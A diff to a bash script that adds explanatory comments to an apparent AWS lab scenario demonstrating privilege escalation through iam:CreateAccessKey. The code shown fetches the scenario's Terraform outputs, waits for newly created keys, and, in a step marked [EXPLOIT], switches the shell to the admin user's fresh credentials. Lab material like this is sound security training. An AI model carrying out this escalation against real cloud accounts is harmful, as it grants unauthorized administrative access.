@@ -48,6 +48,7 @@ echo -e "${YELLOW}Step 1: Retrieving scenario configuration from Terraform${NC}"
 cd ../../../../../..  # Navigate to root of terraform project
 
 # Get the module output using the grouped output pattern
+# Runs terraform output in JSON format, suppressing errors, and parses it using jq to extract the scenario group data.
 MODULE_OUTPUT=$(terraform output -json 2>/dev/null | jq -r '.single_account_privesc_one_hop_to_admin_iam_002_iam_createaccesskey.value // empty')
 
 if [ -z "$MODULE_OUTPUT" ]; then
@@ -173,12 +174,14 @@ echo -e "${GREEN}✓ Successfully created access keys${NC}\n"
 
 # Wait for keys to initialize
 echo -e "${YELLOW}Waiting 15 seconds for keys to initialize...${NC}"
+# sleep pauses the script for eventual consistency of IAM credentials across AWS systems.
 sleep 15
 echo -e "${GREEN}✓ Keys initialized${NC}\n"
 
 # [EXPLOIT] Step 6: Switch to admin user credentials and verify new identity
 echo -e "${YELLOW}Step 6: Switching to admin user credentials${NC}"
 unset AWS_SESSION_TOKEN
+# export updates the shell environment variables, replacing current AWS CLI authentication credentials.
 export AWS_ACCESS_KEY_ID=$NEW_ACCESS_KEY
 export AWS_SECRET_ACCESS_KEY=$NEW_SECRET_KEY
 # Keep region consistent
